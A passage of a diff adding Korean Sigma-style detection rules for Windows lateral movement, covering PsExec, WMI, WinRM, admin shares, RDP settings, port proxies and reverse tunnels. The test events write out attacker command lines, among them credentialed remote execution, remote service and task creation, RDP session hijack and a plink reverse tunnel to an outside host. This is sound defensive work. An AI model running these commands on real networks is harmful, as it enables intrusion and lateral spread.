@@ -1,0 +1,454 @@
+# 측면 이동(Lateral Movement): 원격 실행·관리 공유·원격 데스크톱·터널을 이용해 다른 PC로 옮겨 가는 행위
+# SelS 자체 작성 규칙 (MITRE ATT&CK 기법 설명과 Microsoft 문서 기반)
+area: windows-lolbin-ops
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.lateral_movement]
+rules:
+- key: ops-psexesvc-child
+  title: PsExec 원격 실행 서비스(PSEXESVC)가 프로그램을 실행함
+  description: PsExec 이 다른 PC에서 원격으로 만든 PSEXESVC 서비스가 프로그램을 띄웠다. 관리자도 쓰지만 공격자가 내부 PC를 옮겨 다닐 때 가장 흔히 쓰는 방법이기도 하다.
+  level: medium
+  tags: [attack.t1569.002, attack.t1021.002]
+  falsepositives: [IT 담당자의 PsExec 원격 관리]
+  detection:
+    sel: {ParentImage|endswith: \PSEXESVC.exe}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe, ParentImage: 'C:\Windows\PSEXESVC.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c C:\scripts\daily.bat', ParentProcessName: 'C:\Windows\System32\services.exe'}}}
+- key: ops-psexec-clone-service-child
+  title: PsExec 유사 도구(PAExec·RemCom·CSExec) 서비스가 프로그램을 실행함
+  description: PAExec, RemCom, CSExec 같은 PsExec 대체 도구의 원격 서비스가 프로그램을 띄웠다. 공격 프레임워크가 내부 확산에 자주 쓴다.
+  level: high
+  tags: [attack.t1569.002, attack.t1021.002]
+  detection:
+    sel:
+    - {ParentImage|contains: \PAExec}
+    - ParentImage|endswith: [\RemComSvc.exe, \csexecsvc.exe]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe /c whoami, ParentImage: 'C:\Windows\PAExec-4120-WS01.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe /c whoami, ParentProcessName: 'C:\Windows\PSEXESVC.exe'}}}
+- key: ops-psexec-plaintext-password
+  title: PsExec 명령줄에 원격 계정과 비밀번호를 그대로 입력
+  description: PsExec 을 -u 계정과 -p 비밀번호를 붙여 다른 PC로 실행했다. 탈취한 계정으로 원격 PC에 명령을 내리는 전형적인 내부 확산 모습이다.
+  level: medium
+  tags: [attack.t1021.002, attack.t1569.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\psexec.exe, \psexec64.exe]
+    - {OriginalFileName: psexec.c}
+    sel_host: {CommandLine|contains: ' \\'}
+    sel_u: {CommandLine|windash|contains: ' -u '}
+    sel_p: {CommandLine|windash|contains: ' -p '}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\PsExec64.exe', CommandLine: PsExec64.exe \\192.168.0.20 -u CORP\admin -p Summer2026! -s cmd.exe, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Tools\PsExec64.exe', CommandLine: PsExec64.exe \\192.168.0.20 -s ipconfig, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-wmic-remote-process-create
+  title: wmic 으로 다른 PC에 프로세스 원격 실행
+  description: wmic /node:<원격PC> process call create 로 다른 컴퓨터에서 프로그램을 실행했다. 공격자가 내부 PC로 옮겨 가거나 랜섬웨어를 퍼뜨릴 때 쓴다.
+  level: high
+  tags: [attack.t1047, attack.t1021]
+  detection:
+    sel_img:
+    - Image|endswith: [\wmic.exe]
+    - OriginalFileName: [wmic.exe]
+    sel_node: {CommandLine|contains: '/node:'}
+    sel_call:
+      CommandLine|contains|all: [process, call, create]
+    filter_local:
+      CommandLine|contains: ['/node:localhost', '/node:127.0.0.1', '/node:"localhost"']
+    condition: all of sel_* and not filter_local
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wmic.exe', CommandLine: 'wmic /node:192.168.0.21 /user:CORP\admin process call create "cmd.exe /c C:\Windows\Temp\r.bat"', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\wmic.exe', CommandLine: 'wmic /node:@C:\Users\Public\hosts.txt process call create "C:\Users\Public\enc.exe"', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wmic.exe', CommandLine: 'wmic /node:192.168.0.21 os get caption', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\wmic.exe', CommandLine: 'wmic /node:localhost process call create notepad.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-wmi-exec-output-to-admin-share
+  title: WMI 원격 실행 결과를 ADMIN$ 공유로 저장하는 패턴
+  description: WmiPrvSE 가 띄운 cmd 가 결과를 \\127.0.0.1\ADMIN$\__ 같은 파일로 저장한다. 공개된 원격 실행 도구(wmiexec 계열)의 전형적인 흔적이다.
+  level: critical
+  tags: [attack.t1047, attack.t1021.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\cmd.exe]
+    - OriginalFileName: [Cmd.Exe]
+    sel_out:
+      CommandLine|contains: [\\127.0.0.1\admin$\__, \\localhost\admin$\__]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe /Q /c whoami 1> \\127.0.0.1\ADMIN$\__1733300000.12 2>&1, ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c C:\scripts\inventory.bat', ParentProcessName: 'C:\Windows\System32\wbem\WmiPrvSE.exe'}}}
+- key: ops-smbexec-output-pattern
+  title: 서비스로 명령을 실행해 결과를 C$ 공유로 저장하는 패턴
+  description: cmd 가 \\127.0.0.1\C$\__output 파일로 결과를 저장하고 지운다. 공개된 원격 실행 도구(smbexec 계열)의 전형적인 흔적이다.
+  level: critical
+  tags: [attack.t1569.002, attack.t1021.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\cmd.exe]
+    - OriginalFileName: [Cmd.Exe]
+    sel_out: {CommandLine|contains: \c$\__output}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe /Q /c echo whoami ^> \\127.0.0.1\C$\__output 2^>^&1 > %TEMP%\execute.bat & %COMSPEC% /Q /c %TEMP%\execute.bat & del
+            %TEMP%\execute.bat, ParentImage: 'C:\Windows\System32\services.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe /c copy report.txt \\fs01\c$\reports\, ParentProcessName: 'C:\Windows\System32\explorer.exe'}}}
+- key: ops-atexec-temp-output-pattern
+  title: 예약 작업으로 명령을 실행해 결과를 Windows\Temp 에 남기는 패턴
+  description: 예약 작업이 cmd.exe /C ... > C:\Windows\Temp\xxxx.tmp 2>&1 형태로 명령을 실행했다. 원격 예약 작업 실행 도구(atexec 계열)의 흔적이다.
+  level: high
+  tags: [attack.t1053.005, attack.t1021]
+  detection:
+    sel_img:
+    - Image|endswith: [\cmd.exe]
+    - OriginalFileName: [Cmd.Exe]
+    sel_out: {CommandLine|re|i: '>\s*"?c:\\windows\\temp\\[a-z]{8}\.tmp"?\s+2>&1'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /C whoami > C:\Windows\Temp\XkQpRtzA.tmp 2>&1', ParentImage: 'C:\Windows\System32\svchost.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /C C:\scripts\clean.bat > C:\logs\clean.log 2>&1', ParentProcessName: 'C:\Windows\System32\svchost.exe'}}}
+- key: ops-winrs-remote-command
+  title: winrs 로 다른 PC에서 명령 실행
+  description: winrs -r:<원격PC> 로 WinRM 을 통해 다른 컴퓨터에서 명령을 실행했다. 관리자도 쓰지만 탈취 계정으로 내부 확산할 때 쓰이기도 한다.
+  level: medium
+  tags: [attack.t1021.006]
+  falsepositives: [WinRM 으로 서버를 관리하는 IT 담당자]
+  detection:
+    sel_img:
+    - Image|endswith: [\winrs.exe]
+    - OriginalFileName: [winrs.exe]
+    sel_r: {CommandLine|re|i: '[-/]r(emote)?:\S'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\winrs.exe', CommandLine: 'winrs -r:192.168.0.22 -u:CORP\admin cmd /c whoami', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\winrs.exe', CommandLine: 'winrs /?', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-wsmprovhost-shell-child
+  title: 원격 PowerShell 세션(wsmprovhost)에서 cmd·정찰 명령 실행
+  description: WinRM 원격 세션 프로세스가 cmd, whoami, net 같은 명령을 띄웠다. 다른 PC에서 원격으로 들어와 조작하고 있다는 뜻이다.
+  level: low
+  tags: [attack.t1021.006]
+  falsepositives: [원격 PowerShell 로 서버를 관리하는 IT 담당자]
+  detection:
+    sel_parent: {ParentImage|endswith: \wsmprovhost.exe}
+    sel_img:
+      Image|endswith: [\cmd.exe, \whoami.exe, \net.exe, \net1.exe, \nltest.exe, \systeminfo.exe]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\whoami.exe', CommandLine: whoami /all, ParentImage: 'C:\Windows\System32\wsmprovhost.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\whoami.exe', CommandLine: whoami /all, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-winrm-invoke-process-create
+  title: winrm invoke 로 원격 PC에 프로세스 생성
+  description: winrm invoke Create 로 Win32_Process 를 호출해 다른 PC에서 프로그램을 실행했다.
+  level: high
+  tags: [attack.t1021.006, attack.t1047]
+  detection:
+    sel_cmd:
+      CommandLine|contains|all: [winrm, invoke, create, win32_process]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript //nologo C:\Windows\System32\winrm.vbs invoke Create wmicimv2/Win32_Process @{CommandLine="C:\Users\Public\a.exe"}
+            -r:http://192.168.0.23:5985', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cscript.exe', CommandLine: 'cscript //nologo C:\Windows\System32\winrm.vbs get winrm/config', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-sc-remote-create
+  title: sc 명령으로 다른 PC에 서비스 생성
+  description: sc \\<원격PC> create 로 다른 컴퓨터에 서비스를 만들었다. 원격 PC에서 SYSTEM 권한으로 프로그램을 실행하는 흔한 내부 확산 방법이다.
+  level: high
+  tags: [attack.t1021.002, attack.t1543.003, attack.t1569.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\sc.exe]
+    - OriginalFileName: [sc.exe]
+    sel_host: {CommandLine|re|i: '\bsc(\.exe)?"?\s+\\\\\S+\s+(create|config)\b'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\sc.exe', CommandLine: 'sc \\192.168.0.24 create upd binPath= "C:\Windows\Temp\u.exe" start= demand', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\sc.exe', CommandLine: sc \\192.168.0.24 query Spooler, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-net-use-admin-share
+  title: net use 로 다른 PC의 관리용 공유(ADMIN$·C$) 연결
+  description: net use 로 다른 컴퓨터의 ADMIN$ 또는 C$ 숨김 공유에 연결했다. 파일을 옮겨 원격 실행하려는 내부 확산의 준비 단계일 수 있다.
+  level: medium
+  tags: [attack.t1021.002]
+  falsepositives: [IT 담당자의 원격 관리]
+  detection:
+    sel_img:
+    - Image|endswith: [\net.exe, \net1.exe]
+    - OriginalFileName: [net.exe, net1.exe]
+    sel_u: {CommandLine|contains: ' use '}
+    sel_s: {CommandLine|re|i: '\\\\[^\\\s]+\\(admin|[a-z])\$'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net use \\192.168.0.25\ADMIN$ /user:CORP\admin Summer2026!', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: 'net use Z: \\ws07\c$', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: 'net use Z: \\fs01\share', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-net-use-ipc-with-password
+  title: net use 로 IPC$ 에 계정·비밀번호를 붙여 연결
+  description: 다른 컴퓨터의 IPC$ 에 계정과 비밀번호를 명령줄로 넣어 연결했다. 탈취한 계정이 유효한지 시험하거나 원격 실행을 준비하는 행위다.
+  level: medium
+  tags: [attack.t1021.002, attack.t1078]
+  detection:
+    sel_img:
+    - Image|endswith: [\net.exe, \net1.exe]
+    - OriginalFileName: [net.exe, net1.exe]
+    sel_s: {CommandLine|contains: \ipc$}
+    sel_u: {CommandLine|contains: '/user:'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\net.exe', CommandLine: 'net use \\192.168.0.26\IPC$ /user:administrator "P@ssw0rd"', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', CommandLine: net use \\192.168.0.26\IPC$ /delete, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-copy-to-remote-admin-share
+  title: 다른 PC의 관리용 공유(ADMIN$·C$)로 실행 파일 복사
+  description: copy/xcopy/robocopy 로 다른 컴퓨터의 ADMIN$ 나 C$ 에 파일을 넣었다. 원격 실행이나 랜섬웨어 배포 직전 단계로 자주 보인다.
+  level: high
+  tags: [attack.t1570, attack.t1021.002]
+  detection:
+    sel_img:
+      Image|endswith: [\cmd.exe, \xcopy.exe, \robocopy.exe]
+    sel_op:
+      CommandLine|contains: ['copy ', xcopy, robocopy, 'move ']
+    sel_s: {CommandLine|re|i: '\\\\[^\\\s]+\\(admin\$|[a-z]\$\\windows|[a-z]\$\\programdata|[a-z]\$\\users\\public)'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c copy C:\Users\Public\enc.exe \\192.168.0.27\ADMIN$\enc.exe', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd /c copy report.xlsx \\fs01\share\영업\, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-mstsc-restricted-admin
+  title: mstsc 를 /restrictedadmin 모드로 실행
+  description: 원격 데스크톱을 RestrictedAdmin 모드로 열었다. 비밀번호 없이 해시만으로 원격 접속하는 공격(pass-the-hash)에 쓰일 수 있다.
+  level: medium
+  tags: [attack.t1021.001, attack.t1550.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\mstsc.exe]
+    - OriginalFileName: [mstsc.exe]
+    sel_cmd: {CommandLine|contains: /restrictedadmin}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\mstsc.exe', CommandLine: 'mstsc.exe /restrictedadmin /v:192.168.0.28', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mstsc.exe', CommandLine: 'mstsc.exe /v:192.168.0.28', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-restricted-admin-enable
+  title: reg 명령으로 RDP RestrictedAdmin 모드 켜기
+  description: DisableRestrictedAdmin 을 0 으로 설정해 해시만으로 원격 데스크톱 접속이 가능하게 했다.
+  level: medium
+  tags: [attack.t1550.002, attack.t1112]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_v: {CommandLine|contains: disablerestrictedadmin}
+    sel_d: {CommandLine|re|i: '/d\s+"?0\b'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg add HKLM\System\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /t REG_DWORD /d 0 /f, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: reg add HKLM\System\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /t REG_DWORD /d 1 /f, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-local-account-token-filter
+  title: reg 명령으로 로컬 계정 원격 관리 제한 해제
+  description: LocalAccountTokenFilterPolicy 를 1 로 바꿔 로컬 관리자 계정으로 원격 관리 공유·WMI 접근이 가능하게 했다. 내부 확산을 쉽게 만든다.
+  level: medium
+  tags: [attack.t1112, attack.t1021.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_v: {CommandLine|contains: localaccounttokenfilterpolicy}
+    sel_d: {CommandLine|re|i: '/d\s+"?1\b'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD
+            /d 1 /f, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 0
+            /f, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-enable-rdp
+  title: reg 명령으로 원격 데스크톱 접속 허용
+  description: fDenyTSConnections 를 0 으로 바꿔 원격 데스크톱을 켰다. 공격자가 나중에 화면으로 직접 들어오기 위한 준비일 수 있다.
+  level: medium
+  tags: [attack.t1021.001, attack.t1112]
+  falsepositives: [IT 담당자가 원격 지원을 위해 켜는 경우]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_op: {CommandLine|contains: ' add '}
+    sel_v: {CommandLine|contains: fdenytsconnections}
+    sel_d: {CommandLine|re|i: '/d\s+"?0\b'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f,
+          ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 1 /f, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-netsh-allow-rdp-port
+  title: netsh 로 원격 데스크톱 포트(3389) 허용 규칙 추가
+  description: 방화벽에 3389 포트 허용 규칙을 넣었다. 원격 데스크톱 활성화와 함께 쓰여 외부·내부에서 화면 접속을 열어 준다.
+  level: medium
+  tags: [attack.t1021.001, attack.t1562.004]
+  detection:
+    sel_img:
+    - Image|endswith: [\netsh.exe]
+    - OriginalFileName: [netsh.exe]
+    sel_cmd:
+      CommandLine|contains|all: [add, rule, allow, localport=3389]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\netsh.exe', CommandLine: netsh advfirewall firewall add rule name="RDP" dir=in action=allow protocol=TCP localport=3389, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\netsh.exe', CommandLine: netsh advfirewall firewall show rule name="RDP", ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-netsh-portproxy
+  title: netsh 로 포트 전달(portproxy) 설정
+  description: netsh interface portproxy 로 이 PC가 받은 연결을 다른 PC로 넘기게 했다. 공격자가 내부망 깊은 곳으로 접속을 중계하는 데 쓴다.
+  level: high
+  tags: [attack.command_and_control, attack.t1090]
+  detection:
+    sel_img:
+    - Image|endswith: [\netsh.exe]
+    - OriginalFileName: [netsh.exe]
+    sel_cmd:
+      CommandLine|contains|all: [portproxy, add]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\netsh.exe', CommandLine: netsh interface portproxy add v4tov4 listenport=8443 listenaddress=0.0.0.0 connectport=3389 connectaddress=192.168.0.30,
+          ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\netsh.exe', CommandLine: netsh interface portproxy show all, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-schtasks-remote-create
+  title: schtasks 로 다른 PC에 예약 작업 원격 등록
+  description: schtasks /create /s <원격PC> 로 다른 컴퓨터에 예약 작업을 만들었다. 원격 실행·랜섬웨어 배포에 쓰인다.
+  level: high
+  tags: [attack.t1053.005, attack.t1021]
+  detection:
+    sel_img:
+    - Image|endswith: [\schtasks.exe]
+    - OriginalFileName: [schtasks.exe]
+    sel_c: {CommandLine|contains: /create}
+    sel_s: {CommandLine|re|i: \s/s\s+\S}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /s 192.168.0.31 /u CORP\admin /p Summer2026! /tn upd /tr C:\Windows\Temp\u.exe /sc once
+            /st 23:59 /ru SYSTEM', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\schtasks.exe', CommandLine: schtasks /query /s 192.168.0.31, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /tn upd /tr "C:\Program Files\Upd\u.exe" /sc daily', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-reg-remote-add
+  title: reg 명령으로 다른 PC의 레지스트리 원격 변경
+  description: reg add \\<원격PC>\... 로 다른 컴퓨터의 레지스트리를 바꿨다. 원격으로 자동 실행 등록이나 보안 설정 해제를 할 때 쓰인다.
+  level: medium
+  tags: [attack.t1112, attack.t1021]
+  detection:
+    sel_img:
+    - Image|endswith: [\reg.exe]
+    - OriginalFileName: [reg.exe]
+    sel_cmd: {CommandLine|re|i: '\s(add|delete|import)\s+"?\\\\[^\\\s]+\\hk'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\reg.exe', CommandLine: 'reg add \\192.168.0.32\HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v u /d C:\Windows\Temp\u.exe /f', ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: reg query \\192.168.0.32\HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion /v ProductName, ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-tscon-session-hijack
+  title: tscon 으로 다른 사용자의 원격 데스크톱 세션 가로채기
+  description: SYSTEM 권한으로 tscon 을 실행해 다른 사용자의 RDP 세션에 비밀번호 없이 붙었다. 로그인한 관리자의 화면을 그대로 빼앗는 수법이다.
+  level: high
+  tags: [attack.t1563.002]
+  detection:
+    sel_img:
+    - Image|endswith: [\tscon.exe]
+    - OriginalFileName: [tscon.exe]
+    sel_user:
+    - User|contains: [NT AUTHORITY\SYSTEM]
+    - {SubjectUserSid: S-1-5-18}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\tscon.exe', CommandLine: 'tscon 2 /dest:rdp-tcp#5', ParentImage: 'C:\Windows\System32\cmd.exe', User: NT AUTHORITY\SYSTEM}}}
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\tscon.exe', CommandLine: 'tscon.exe 3 /dest:console', ParentProcessName: 'C:\Windows\System32\cmd.exe', SubjectUserSid: S-1-5-18, SubjectUserName: TESTHOST$,
+          SubjectDomainName: WORKGROUP}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\tscon.exe', CommandLine: 'tscon 2 /dest:console /password:*', ParentImage: 'C:\Windows\System32\cmd.exe', User: CORP\admin}}}
+- key: ops-mmc-dcom-child-shell
+  title: DCOM 으로 원격 호출된 MMC 가 cmd·powershell 실행
+  description: -Embedding 으로 원격 호출된 mmc.exe 가 명령창을 띄웠다. DCOM(MMC20.Application)을 이용한 원격 실행 수법이다.
+  level: high
+  tags: [attack.t1021.003]
+  detection:
+    sel_parent: {ParentImage|endswith: \mmc.exe, ParentCommandLine|contains: -embedding}
+    sel_img:
+      Image|endswith: [\cmd.exe, \powershell.exe, \pwsh.exe, \mshta.exe, \rundll32.exe]
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c C:\Windows\Temp\r.bat', ParentImage: 'C:\Windows\System32\mmc.exe', ParentCommandLine: 'C:\Windows\system32\mmc.exe
+            -Embedding'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', CommandLine: cmd.exe, ParentImage: 'C:\Windows\System32\mmc.exe', ParentCommandLine: '"C:\Windows\system32\mmc.exe" "C:\Windows\system32\compmgmt.msc"'}}}
+- key: ops-plink-reverse-tunnel
+  title: plink 로 SSH 역방향 터널 생성
+  description: PuTTY 의 plink 를 -R 옵션으로 실행해 외부 서버에서 이 PC(또는 내부망)로 들어오는 터널을 열었다. 공격자가 방화벽을 우회해 RDP 등에 접속하는 수법이다.
+  level: high
+  tags: [attack.command_and_control, attack.t1572]
+  detection:
+    sel_img:
+    - {Image|endswith: \plink.exe}
+    - {OriginalFileName: Plink}
+    sel_cmd: {CommandLine|windash|contains: ' -R '}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Users\Public\plink.exe', CommandLine: 'plink.exe -ssh -l user -pw pass -R 203.0.113.5:4433:127.0.0.1:3389 203.0.113.5', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\PuTTY\plink.exe', CommandLine: plink.exe -ssh admin@192.168.0.40 uptime, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
+- key: ops-ssh-reverse-or-socks-tunnel
+  title: Windows 기본 ssh 로 역방향·SOCKS 터널 생성
+  description: Windows 에 들어 있는 ssh.exe 를 -R 또는 -D 옵션으로 실행했다. 외부에서 내부로 들어오는 통로나 프록시를 만드는 데 쓰인다.
+  level: medium
+  tags: [attack.command_and_control, attack.t1572]
+  falsepositives: [개발자의 SSH 포트 전달 사용]
+  detection:
+    sel_img: {Image|endswith: \ssh.exe, Image|contains: \OpenSSH\}
